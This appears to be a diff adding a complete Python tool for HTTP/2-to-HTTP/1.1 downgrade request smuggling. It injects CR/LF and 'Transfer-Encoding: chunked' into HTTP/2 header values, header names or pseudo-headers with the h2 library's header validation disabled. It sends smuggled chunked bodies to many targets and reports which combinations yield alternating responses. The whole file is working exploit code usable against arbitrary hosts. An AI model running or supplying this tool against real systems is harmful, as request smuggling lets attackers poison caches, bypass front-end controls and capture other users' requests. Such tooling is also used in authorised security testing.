@@ -1,0 +1,649 @@
+#!/usr/bin/env python3
+from __future__ import annotations
+
+import argparse
+import difflib
+import itertools
+import json
+import logging
+import socket
+import ssl
+import sys
+from dataclasses import dataclass, field, asdict
+from enum import Enum
+from pathlib import Path
+from urllib.parse import urlsplit
+
+from h2.config import H2Configuration
+from h2.connection import H2Connection
+from h2.events import (
+    DataReceived,
+    ResponseReceived,
+    StreamEnded,
+    StreamReset,
+)
+
+logging.basicConfig(
+    level=logging.INFO,
+    format="%(asctime)s [%(levelname)s] %(message)s",
+    datefmt="%H:%M:%S",
+)
+log = logging.getLogger("h2_crlf_smuggler")
+
+
+# ---------------------------------------------------------------------------
+# Techniques & line endings
+# ---------------------------------------------------------------------------
+
+class Technique(str, Enum):
+    HEADER_VALUE = "header-value"
+    HEADER_NAME = "header-name"
+    REQUEST_LINE = "request-line"
+
+
+class LineEnding(str, Enum):
+    CRLF = "crlf"
+    LF = "lf"
+
+
+SEPARATORS: dict[str, str] = {
+    LineEnding.CRLF.value: "\r\n",
+    LineEnding.LF.value: "\n",
+}
+
+
+def separator_for(line_ending: str) -> str:
+    return SEPARATORS[line_ending]
+
+
+def validate_injection_string(s: str) -> None:
+    """
+    Reject bytes that are invalid at every layer regardless of validation
+    bypass (NUL is forbidden in HTTP/2 HPACK and will typically cause the
+    peer to drop the stream/connection outright, telling us nothing useful).
+    CR/LF are deliberately NOT rejected here — they're the payload.
+    """
+    if "\x00" in s:
+        raise ValueError(f"Injection string contains a NUL byte, which is never usable: {s!r}")
+
+
+# ---------------------------------------------------------------------------
+# Config / target parsing
+# ---------------------------------------------------------------------------
+
+@dataclass
+class Target:
+    host: str
+    port: int = 443
+    path: str = "/"
+
+    @classmethod
+    def from_spec(cls, spec: str, default_path: str = "/") -> "Target":
+        spec = spec.strip()
+        if not spec:
+            raise ValueError("Empty target spec")
+
+        if "://" in spec:
+            parsed = urlsplit(spec)
+            if not parsed.hostname:
+                raise ValueError(f"Could not parse hostname from: {spec!r}")
+            return cls(
+                host=parsed.hostname,
+                port=parsed.port or 443,
+                path=parsed.path or default_path,
+            )
+
+        if ":" in spec and not spec.startswith("["):
+            host, _, port_str = spec.rpartition(":")
+            try:
+                return cls(host=host, port=int(port_str), path=default_path)
+            except ValueError:
+                pass
+
+        return cls(host=spec, port=443, path=default_path)
+
+
+@dataclass
+class SmugglerConfig:
+    method: str = "POST"
+    authority: str | None = None
+    carrier_header_name: str = "user-agent"
+    carrier_value_prefix: str = "Mozilla/5.0"   # kept name-compatible with --ua-prefix
+    carrier_value_for_name_technique: str = "probe"
+    injected_header: str = "Transfer-Encoding: chunked"
+    smuggled_body: str = "SMUGGLED"
+    extra_headers: list[tuple[str, str]] = field(default_factory=list)
+    techniques: list[str] = field(default_factory=lambda: [Technique.HEADER_VALUE.value])
+    line_endings: list[str] = field(default_factory=lambda: [LineEnding.CRLF.value])
+    request_line_pseudo_header: str = ":path"
+    repeat: int = 2
+    insecure: bool = False
+    timeout: float = 10.0
+
+    def resolved_authority(self, target: Target) -> str:
+        if self.authority:
+            return self.authority
+        if target.port == 443:
+            return target.host
+        return f"{target.host}:{target.port}"
+
+    def injected_field(self, line_ending: str) -> str:
+        """The '<carrier><sep><injected header line>' payload shared by
+        header-value and request-line techniques."""
+        sep = separator_for(line_ending)
+        return f"{self.carrier_value_prefix}{sep}{self.injected_header}"
+
+    def injected_name(self, line_ending: str) -> str:
+        """The '<carrier name><sep><injected header line>' payload for the
+        header-name technique."""
+        sep = separator_for(line_ending)
+        return f"{self.carrier_header_name}{sep}{self.injected_header}"
+
+
+@dataclass
+class AttemptResult:
+    attempt: int
+    technique: str
+    line_ending: str
+    status: str | None
+    body_preview: str
+
+
+@dataclass
+class TargetResult:
+    host: str
+    port: int
+    path: str
+    attempts: list[AttemptResult] = field(default_factory=list)
+    error: str | None = None
+
+    def statuses_for(self, technique: str, line_ending: str) -> list[str | None]:
+        return [
+            a.status for a in self.attempts
+            if a.technique == technique and a.line_ending == line_ending
+        ]
+
+    def confirmed_combinations(self) -> list[tuple[str, str]]:
+        """Which (technique, line_ending) combos showed alternating statuses."""
+        combos = {(a.technique, a.line_ending) for a in self.attempts}
+        confirmed = []
+        for technique, line_ending in combos:
+            valid = [s for s in self.statuses_for(technique, line_ending) if s is not None]
+            if len(set(valid)) > 1:
+                confirmed.append((technique, line_ending))
+        return confirmed
+
+
+# ---------------------------------------------------------------------------
+# Header construction (the part that changed most)
+# ---------------------------------------------------------------------------
+
+def build_headers(
+    target: Target, cfg: SmugglerConfig, technique: str, line_ending: str
+) -> tuple[dict[str, str], list[tuple[str, str]]]:
+    """
+    Returns (pseudo_headers, regular_headers) separately, so debug/prediction
+    code can treat them differently (pseudo-headers assemble the request
+    line on downgrade; regular headers become header lines).
+    """
+    pseudo: dict[str, str] = {
+        ":method": cfg.method,
+        ":path": target.path,
+        ":scheme": "https",
+        ":authority": cfg.resolved_authority(target),
+    }
+
+    regular: list[tuple[str, str]] = list(cfg.extra_headers)
+
+    if technique == Technique.HEADER_VALUE.value:
+        value = cfg.injected_field(line_ending)
+        validate_injection_string(value)
+        regular.append((cfg.carrier_header_name, value))
+
+    elif technique == Technique.HEADER_NAME.value:
+        name = cfg.injected_name(line_ending)
+        validate_injection_string(name)
+        regular.append((name, cfg.carrier_value_for_name_technique))
+
+    elif technique == Technique.REQUEST_LINE.value:
+        target_pseudo = cfg.request_line_pseudo_header
+        if target_pseudo not in pseudo:
+            raise ValueError(f"Unsupported pseudo-header for request-line injection: {target_pseudo!r}")
+        sep = separator_for(line_ending)
+        injected_value = f"{pseudo[target_pseudo]}{sep}{cfg.injected_header}"
+        validate_injection_string(injected_value)
+        pseudo[target_pseudo] = injected_value
+        # Add a harmless marker header so the request still looks "normal"
+        # aside from the pseudo-header injection under test.
+        regular.append((cfg.carrier_header_name, cfg.carrier_value_prefix))
+
+    else:
+        raise ValueError(f"Unknown technique: {technique!r}")
+
+    return pseudo, regular
+
+
+def headers_as_h2_list(pseudo: dict[str, str], regular: list[tuple[str, str]]) -> list[tuple[str, str]]:
+    """Pseudo-headers must come first in the HEADERS frame per RFC 9113."""
+    ordered = [
+        (":method", pseudo[":method"]),
+        (":path", pseudo[":path"]),
+        (":scheme", pseudo[":scheme"]),
+        (":authority", pseudo[":authority"]),
+    ]
+    ordered.extend(regular)
+    return ordered
+
+
+# ---------------------------------------------------------------------------
+# Debugging / prediction helpers
+# ---------------------------------------------------------------------------
+
+_CONTROL_CHAR_SYMBOLS = {"\r": "␍", "\n": "␊", "\x00": "␀"}
+
+
+def annotate_special_chars(text: str) -> str:
+    """Render CR/LF/NUL as visible symbols inline, so every occurrence can
+    be seen in one line instead of appearing as an actual line break."""
+    out = text
+    for ch, symbol in _CONTROL_CHAR_SYMBOLS.items():
+        out = out.replace(ch, symbol)
+    return out
+
+
+def find_unusual_chars(text: str) -> list[dict]:
+    """Locate every CR/LF/NUL in a string, with its index and surrounding
+    context, so the exact injection point is visible rather than implied."""
+    found = []
+    for idx, ch in enumerate(text):
+        if ch in _CONTROL_CHAR_SYMBOLS:
+            start = max(0, idx - 10)
+            end = min(len(text), idx + 10)
+            found.append(
+                {
+                    "index": idx,
+                    "char": _CONTROL_CHAR_SYMBOLS[ch],
+                    "context": annotate_special_chars(text[start:end]),
+                }
+            )
+    return found
+
+
+def predict_http11_downgrade(
+    pseudo: dict[str, str], regular: list[tuple[str, str]], body: bytes
+) -> str:
+    """
+    Best-effort simulation of how a naive HTTP/2 -> HTTP/1.1 downgrader
+    would reconstruct this request as text. This is a PREDICTION based on
+    the bytes we're sending, not an observation of what the real front-end
+    or backend actually parsed — we have no visibility into that. It exists
+    to show, before you ever hit the network, exactly where an embedded
+    CR/LF would land if it were (mis)interpreted as a real line break.
+    """
+    request_line = f"{pseudo[':method']} {pseudo[':path']} HTTP/1.1"
+    lines = [request_line, f"Host: {pseudo[':authority']}"]
+    for name, value in regular:
+        lines.append(f"{name}: {value}")
+    header_block = "\r\n".join(lines)
+    body_text = body.decode("utf-8", errors="replace")
+    return header_block + "\r\n\r\n" + body_text
+
+
+def sanitized_baseline(pseudo: dict[str, str], regular: list[tuple[str, str]], body: bytes) -> str:
+    """
+    Same reconstruction, but with any embedded CR/LF/NUL in a field
+    stripped first — i.e. what a *correctly implemented* downgrader
+    would have produced from the same input. Diffing this against
+    predict_http11_downgrade() isolates exactly what the injection adds.
+    """
+    def strip(s: str) -> str:
+        return s.replace("\r", "").replace("\n", "").replace("\x00", "")
+
+    clean_pseudo = {k: strip(v) for k, v in pseudo.items()}
+    clean_regular = [(strip(n), strip(v)) for n, v in regular]
+    return predict_http11_downgrade(clean_pseudo, clean_regular, body)
+
+
+def diff_predicted_vs_sanitized(predicted: str, sanitized: str) -> str:
+    diff_lines = difflib.unified_diff(
+        sanitized.splitlines(keepends=True),
+        predicted.splitlines(keepends=True),
+        fromfile="sanitized (hypothetical, no injection)",
+        tofile="predicted (as sent, injection present)",
+    )
+    return "".join(diff_lines)
+
+
+def log_request_debug(
+    target: Target,
+    technique: str,
+    line_ending: str,
+    pseudo: dict[str, str],
+    regular: list[tuple[str, str]],
+    body: bytes,
+) -> None:
+    log.debug("---- [%s / %s] Generated HTTP/2 request ----", technique, line_ending)
+    for name, value in headers_as_h2_list(pseudo, regular):
+        log.debug("  %s: %r", name, value)
+
+    predicted = predict_http11_downgrade(pseudo, regular, body)
+    log.debug("---- Expected HTTP/1.1 representation (plain) ----")
+    for line in predicted.splitlines():
+        log.debug("  %s", line)
+
+    log.debug("---- Expected HTTP/1.1 representation (annotated) ----")
+    log.debug("  %s", annotate_special_chars(predicted))
+
+    unusual = find_unusual_chars(predicted)
+    log.debug("---- Location of unusual characters (%d found) ----", len(unusual))
+    for u in unusual:
+        log.debug("  idx=%d char=%s context=%r", u["index"], u["char"], u["context"])
+
+    sanitized = sanitized_baseline(pseudo, regular, body)
+    diff_text = diff_predicted_vs_sanitized(predicted, sanitized)
+    if diff_text:
+        log.debug("---- Diff vs hypothetical clean reconstruction ----")
+        for line in diff_text.splitlines():
+            log.debug("  %s", line)
+
+
+# ---------------------------------------------------------------------------
+# HTTP/2 plumbing (unchanged from before, aside from header construction)
+# ---------------------------------------------------------------------------
+
+def connect_h2(target: Target, cfg: SmugglerConfig) -> ssl.SSLSocket:
+    ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+    ctx.set_alpn_protocols(["h2"])
+    if cfg.insecure:
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+
+    raw_sock = socket.create_connection((target.host, target.port), timeout=cfg.timeout)
+    tls_sock = ctx.wrap_socket(raw_sock, server_hostname=target.host)
+
+    negotiated = tls_sock.selected_alpn_protocol()
+    if negotiated != "h2":
+        tls_sock.close()
+        raise RuntimeError(f"Server did not negotiate HTTP/2 via ALPN (got: {negotiated!r})")
+    return tls_sock
+
+
+def send_smuggle_request(
+    sock: ssl.SSLSocket,
+    conn: H2Connection,
+    target: Target,
+    cfg: SmugglerConfig,
+    technique: str,
+    line_ending: str,
+) -> int:
+    pseudo, regular = build_headers(target, cfg, technique, line_ending)
+    log_request_debug(target, technique, line_ending, pseudo, regular, b"")
+
+    stream_id = conn.get_next_available_stream_id()
+    headers = headers_as_h2_list(pseudo, regular)
+    body = ("0\r\n\r\n" + cfg.smuggled_body).encode("utf-8")
+
+    conn.send_headers(stream_id, headers, end_stream=False)
+    conn.send_data(stream_id, body, end_stream=True)
+    sock.sendall(conn.data_to_send())
+
+    return stream_id
+
+
+def read_response(
+    sock: ssl.SSLSocket, conn: H2Connection, stream_id: int, timeout: float
+) -> tuple[str | None, bytes]:
+    sock.settimeout(timeout)
+    status: str | None = None
+    body_chunks: list[bytes] = []
+    stream_done = False
+
+    while not stream_done:
+        try:
+            data = sock.recv(65536)
+        except socket.timeout:
+            log.warning("Timed out waiting for response on stream %d", stream_id)
+            break
+
+        if not data:
+            log.warning("Connection closed by peer")
+            break
+
+        for event in conn.receive_data(data):
+            if isinstance(event, ResponseReceived) and event.stream_id == stream_id:
+                for name, value in event.headers:
+                    if name in (b":status", ":status"):
+                        status = value.decode() if isinstance(value, bytes) else value
+            elif isinstance(event, DataReceived) and event.stream_id == stream_id:
+                body_chunks.append(event.data)
+                conn.acknowledge_received_data(len(event.data), stream_id)
+            elif isinstance(event, StreamEnded) and event.stream_id == stream_id:
+                stream_done = True
+            elif isinstance(event, StreamReset) and event.stream_id == stream_id:
+                log.warning("Stream %d was reset by the server", stream_id)
+                stream_done = True
+
+        outbound = conn.data_to_send()
+        if outbound:
+            sock.sendall(outbound)
+
+    return status, b"".join(body_chunks)
+
+
+# ---------------------------------------------------------------------------
+# Per-target execution
+# ---------------------------------------------------------------------------
+
+def run_target(target: Target, cfg: SmugglerConfig) -> TargetResult:
+    result = TargetResult(host=target.host, port=target.port, path=target.path)
+    combos = list(itertools.product(cfg.techniques, cfg.line_endings))
+
+    for technique, line_ending in combos:
+        for attempt_num in range(1, cfg.repeat + 1):
+            sock: ssl.SSLSocket | None = None
+            try:
+                sock = connect_h2(target, cfg)
+                h2_config = H2Configuration(
+                    client_side=True,
+                    header_encoding="utf-8",
+                    validate_outbound_headers=False,
+                    normalize_outbound_headers=False,
+                )
+                conn = H2Connection(config=h2_config)
+                conn.initiate_connection()
+                sock.sendall(conn.data_to_send())
+
+                stream_id = send_smuggle_request(sock, conn, target, cfg, technique, line_ending)
+                status, body = read_response(sock, conn, stream_id, cfg.timeout)
+
+                preview = body[:150].decode("utf-8", errors="replace")
+                result.attempts.append(
+                    AttemptResult(attempt_num, technique, line_ending, status, preview)
+                )
+            except Exception as exc:
+                log.error(
+                    "[%s] %s/%s attempt %d failed: %s",
+                    target.host, technique, line_ending, attempt_num, exc,
+                )
+                result.attempts.append(
+                    AttemptResult(attempt_num, technique, line_ending, None, str(exc))
+                )
+                result.error = str(exc)
+            finally:
+                if sock is not None:
+                    sock.close()
+
+    return result
+
+
+def run_all(targets: list[Target], cfg: SmugglerConfig) -> list[TargetResult]:
+    results: list[TargetResult] = []
+    total = len(targets)
+
+    for idx, target in enumerate(targets, start=1):
+        log.info("=== [%d/%d] %s:%d%s ===", idx, total, target.host, target.port, target.path)
+        result = run_target(target, cfg)
+
+        for attempt in result.attempts:
+            log.info(
+                "  [%s/%s] attempt %d -> status=%s  body[:80]=%r",
+                attempt.technique, attempt.line_ending, attempt.attempt,
+                attempt.status, attempt.body_preview[:80],
+            )
+
+        confirmed = result.confirmed_combinations()
+        if confirmed:
+            log.info("  CONFIRMED combinations (alternating status): %s", confirmed)
+        elif result.error:
+            log.info("  RESULT: error during run — %s", result.error)
+        else:
+            log.info("  RESULT: no combination showed an alternating pattern")
+
+        results.append(result)
+
+    return results
+
+
+def print_summary_table(results: list[TargetResult]) -> None:
+    log.info("")
+    log.info("=== Summary ===")
+    header = f"{'HOST':35} {'TECHNIQUE':14} {'LINE-END':9} {'STATUSES':20} {'CONFIRMED':10}"
+    log.info(header)
+    log.info("-" * len(header))
+    for r in results:
+        combos = {(a.technique, a.line_ending) for a in r.attempts}
+        confirmed_combos = set(r.confirmed_combinations())
+        for technique, line_ending in sorted(combos):
+            statuses = r.statuses_for(technique, line_ending)
+            statuses_str = ",".join(s or "ERR" for s in statuses)
+            is_confirmed = (technique, line_ending) in confirmed_combos
+            log.info(
+                f"{r.host:35} {technique:14} {line_ending:9} {statuses_str:20} {str(is_confirmed):10}"
+            )
+
+
+def write_json_report(results: list[TargetResult], output_path: Path) -> None:
+    payload = [asdict(r) for r in results]
+    output_path.write_text(json.dumps(payload, indent=2))
+    log.info("Report written to %s", output_path)
+
+
+# ---------------------------------------------------------------------------
+# CLI
+# ---------------------------------------------------------------------------
+
+def parse_extra_header(value: str) -> tuple[str, str]:
+    if ":" not in value:
+        raise argparse.ArgumentTypeError(f"Extra header must be 'Name: Value', got: {value!r}")
+    name, _, val = value.partition(":")
+    return name.strip(), val.strip()
+
+
+def load_targets_file(path: Path) -> list[str]:
+    lines = path.read_text().splitlines()
+    return [line.strip() for line in lines if line.strip() and not line.strip().startswith("#")]
+
+
+def build_arg_parser() -> argparse.ArgumentParser:
+    parser = argparse.ArgumentParser(
+        description="HTTP/2-downgrade CRLF/LF injection smuggling tester, multi-target, multi-technique."
+    )
+    parser.add_argument("targets", nargs="*", help="Target host(s) or URL(s)")
+    parser.add_argument("--host", default=None, help="Single target host (legacy, same as positional)")
+    parser.add_argument("--targets-file", type=Path, default=None)
+    parser.add_argument("--path", default="/", help="Default path for bare-host targets")
+    parser.add_argument("--method", default="POST")
+    parser.add_argument("--authority", default=None)
+    parser.add_argument("--ua-prefix", default="Mozilla/5.0", dest="carrier_value_prefix")
+    parser.add_argument("--carrier-header-name", default="user-agent")
+    parser.add_argument(
+        "--carrier-value-for-name-technique",
+        default="probe",
+        help="Value used for the carrier header when technique=header-name",
+    )
+    parser.add_argument("--injected-header", default="Transfer-Encoding: chunked")
+    parser.add_argument("--smuggled-body", default="SMUGGLED")
+    parser.add_argument(
+        "--extra-header", action="append", type=parse_extra_header, default=[], dest="extra_headers"
+    )
+    parser.add_argument(
+    "--technique",
+    nargs="+",
+    choices=[t.value for t in Technique],
+    default=[t.value for t in Technique],  # changed: all three by default
+    help="One or more techniques to test (default: all three)",
+)
+    parser.add_argument(
+        "--line-ending",
+        nargs="+",
+        choices=[le.value for le in LineEnding],
+        default=[LineEnding.CRLF.value],
+        help="One or both line-ending formats to test (default: crlf, matching prior behavior)",
+    )
+    parser.add_argument(
+        "--request-line-pseudo-header",
+        default=":path",
+        choices=[":path", ":method", ":authority"],
+        help="Pseudo-header to inject into for technique=request-line (default: :path)",
+    )
+    parser.add_argument("--repeat", type=int, default=2)
+    parser.add_argument("--insecure", action="store_true")
+    parser.add_argument("--timeout", type=float, default=10.0)
+    parser.add_argument("--output", type=Path, default=None)
+    parser.add_argument("-v", "--verbose", action="store_true")
+    return parser
+
+
+def main() -> int:
+    parser = build_arg_parser()
+    args = parser.parse_args()
+
+    if args.verbose:
+        log.setLevel(logging.DEBUG)
+
+    raw_specs: list[str] = list(args.targets)
+    if args.host:
+        raw_specs.append(args.host)
+    if args.targets_file:
+        if not args.targets_file.exists():
+            log.error("Targets file not found: %s", args.targets_file)
+            return 1
+        raw_specs.extend(load_targets_file(args.targets_file))
+
+    if not raw_specs:
+        parser.error("No targets given. Use positional args, --host, or --targets-file.")
+
+    try:
+        targets = [Target.from_spec(spec, default_path=args.path) for spec in raw_specs]
+    except ValueError as exc:
+        log.error("Failed to parse targets: %s", exc)
+        return 1
+
+    cfg = SmugglerConfig(
+        method=args.method,
+        authority=args.authority,
+        carrier_header_name=args.carrier_header_name,
+        carrier_value_prefix=args.carrier_value_prefix,
+        carrier_value_for_name_technique=args.carrier_value_for_name_technique,
+        injected_header=args.injected_header,
+        smuggled_body=args.smuggled_body,
+        extra_headers=args.extra_headers,
+        techniques=args.technique,
+        line_endings=args.line_ending,
+        request_line_pseudo_header=args.request_line_pseudo_header,
+        repeat=args.repeat,
+        insecure=args.insecure,
+        timeout=args.timeout,
+    )
+
+    results = run_all(targets, cfg)
+    print_summary_table(results)
+
+    if args.output:
+        write_json_report(results, args.output)
+
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
